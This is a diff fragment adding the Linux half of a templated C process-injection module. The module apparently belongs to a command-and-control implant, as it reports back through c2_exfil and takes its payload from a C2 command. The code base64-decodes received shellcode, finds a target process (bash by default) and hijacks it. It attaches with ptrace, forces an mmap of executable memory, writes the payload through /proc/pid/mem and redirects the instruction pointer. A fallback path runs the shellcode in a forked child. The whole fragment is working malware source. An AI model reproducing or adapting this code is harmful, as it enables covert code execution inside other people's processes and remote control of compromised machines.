+
+#else /* !_WIN32 */
+
+/* ── Linux proc_mem injection ── */
+
+static const unsigned char _b64d_linux[256] = {
+    ['A']=0,['B']=1,['C']=2,['D']=3,['E']=4,['F']=5,['G']=6,['H']=7,
+    ['I']=8,['J']=9,['K']=10,['L']=11,['M']=12,['N']=13,['O']=14,['P']=15,
+    ['Q']=16,['R']=17,['S']=18,['T']=19,['U']=20,['V']=21,['W']=22,['X']=23,
+    ['Y']=24,['Z']=25,['a']=26,['b']=27,['c']=28,['d']=29,['e']=30,['f']=31,
+    ['g']=32,['h']=33,['i']=34,['j']=35,['k']=36,['l']=37,['m']=38,['n']=39,
+    ['o']=40,['p']=41,['q']=42,['r']=43,['s']=44,['t']=45,['u']=46,['v']=47,
+    ['w']=48,['x']=49,['y']=50,['z']=51,['0']=52,['1']=53,['2']=54,['3']=55,
+    ['4']=56,['5']=57,['6']=58,['7']=59,['8']=60,['9']=61,['+']=62,['/']=63,
+};
+
+static unsigned char *b64_decode_linux(const char *in, size_t *out_len) {
+    size_t ilen = strlen(in);
+    if (ilen == 0) return NULL;
+    size_t olen = (ilen / 4) * 3;
+    if (in[ilen-1]=='=') olen--;
+    if (ilen>1 && in[ilen-2]=='=') olen--;
+    unsigned char *out = (unsigned char *)malloc(olen);
+    if (!out) return NULL;
+    size_t i=0, j=0;
+    while (i < ilen) {
+        unsigned int a=(i<ilen)?_b64d_linux[(unsigned char)in[i++]]:0;
+        unsigned int b=(i<ilen)?_b64d_linux[(unsigned char)in[i++]]:0;
+        unsigned int c=(i<ilen)?_b64d_linux[(unsigned char)in[i++]]:0;
+        unsigned int d=(i<ilen)?_b64d_linux[(unsigned char)in[i++]]:0;
+        unsigned int triple=(a<<18)|(b<<12)|(c<<6)|d;
+        if(j<olen) out[j++]=(triple>>16)&0xFF;
+        if(j<olen) out[j++]=(triple>>8)&0xFF;
+        if(j<olen) out[j++]=triple&0xFF;
+    }
+    *out_len = olen;
+    return out;
+}
+
+void mod_process_inject_migrate(void) {}
+void mod_process_inject_inject_pid(unsigned int pid, const char *tech) {
+    (void)pid; (void)tech;
+    char resp[64];
+    snprintf(resp, sizeof(resp), "{\"ok\":false,\"err\":\"not_supported_linux\"}");
+    c2_exfil("PROCINJECT", resp, (int)strlen(resp));
+}
+
+{% if 'proc_mem' in techniques %}
+static pid_t _find_pid(const char *name) {
+    DIR *d = opendir("/proc");
+    if (!d) return -1;
+    struct dirent *ent; pid_t found = -1;
+    while ((ent = readdir(d)) != NULL) {
+        char *end; long pid = strtol(ent->d_name, &end, 10);
+        if (*end != '\0') continue;
+        char comm[256]; snprintf(comm, sizeof(comm), "/proc/%ld/comm", pid);
+        FILE *f = fopen(comm, "r"); if (!f) continue;
+        char buf[256]={0}; fgets(buf, sizeof(buf), f); fclose(f);
+        buf[strcspn(buf, "\n")] = 0;
+        if (strcmp(buf, name) == 0) { found = (pid_t)pid; break; }
+    }
+    closedir(d);
+    return found;
+}
+static int _inject_sc_procmem(const unsigned char *sc, size_t sc_sz) {
+    pid_t pid = _find_pid("{{ mod.target_process | default('bash') }}");
+    if (pid <= 0) return -1;
+    if (ptrace(PTRACE_ATTACH, pid, NULL, NULL) < 0) return -1;
+    waitpid(pid, NULL, 0);
+    char mem_path[64]; snprintf(mem_path, sizeof(mem_path), "/proc/%d/mem", pid);
+    struct user_regs_struct regs, saved;
+    ptrace(PTRACE_GETREGS, pid, NULL, &saved); regs = saved;
+#ifdef __x86_64__
+    regs.rax=9; regs.rdi=0; regs.rsi=sc_sz; regs.rdx=7; regs.r10=0x22; regs.r8=-1; regs.r9=0;
+#else
+    regs.eax=192; regs.ebx=0; regs.ecx=sc_sz; regs.edx=7; regs.esi=0x22; regs.edi=-1; regs.ebp=0;
+#endif
+    ptrace(PTRACE_SETREGS, pid, NULL, &regs);
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, NULL, 0);
+    ptrace(PTRACE_SYSCALL, pid, NULL, NULL); waitpid(pid, NULL, 0);
+    ptrace(PTRACE_GETREGS, pid, NULL, &regs);
+#ifdef __x86_64__
+    unsigned long addr = regs.rax;
+#else
+    unsigned long addr = regs.eax;
+#endif
+    if ((long)addr < 0) { ptrace(PTRACE_SETREGS,pid,NULL,&saved); ptrace(PTRACE_DETACH,pid,NULL,NULL); return -1; }
+    int fd = open(mem_path, O_WRONLY); if (fd < 0) { ptrace(PTRACE_SETREGS,pid,NULL,&saved); ptrace(PTRACE_DETACH,pid,NULL,NULL); return -1; }
+    lseek(fd, (off_t)addr, SEEK_SET); write(fd, sc, sc_sz); close(fd);
+    ptrace(PTRACE_SETREGS, pid, NULL, &saved);
+#ifdef __x86_64__
+    regs.rip = addr;
+#else
+    regs.eip = addr;
+#endif
+    ptrace(PTRACE_SETREGS, pid, NULL, &regs);
+    ptrace(PTRACE_DETACH, pid, NULL, NULL);
+    return 0;
+}
+{% endif %}
+
+void mod_process_inject_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return;
+    size_t sc_sz = 0;
+    unsigned char *sc = b64_decode_linux(arg, &sc_sz);
+    if (!sc || sc_sz == 0) return;
+{% if 'proc_mem' in techniques %}
+    _inject_sc_procmem(sc, sc_sz);
+{% else %}
+    void *mem = mmap(NULL, sc_sz, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+    if (mem != MAP_FAILED) {
+        memcpy(mem, sc, sc_sz);
+        mprotect(mem, sc_sz, PROT_READ|PROT_EXEC);
+        if (fork() == 0) { ((void(*)(void))mem)(); _exit(0); }
+        munmap(mem, sc_sz);
+    }
+{% endif %}
+    memset(sc, 0, sc_sz);
+    free(sc);
+}
+
+int mod_process_inject_tick(const char *host, int port) { (void)host; (void)port; return 0; }
+
+#endif /* _WIN32 */
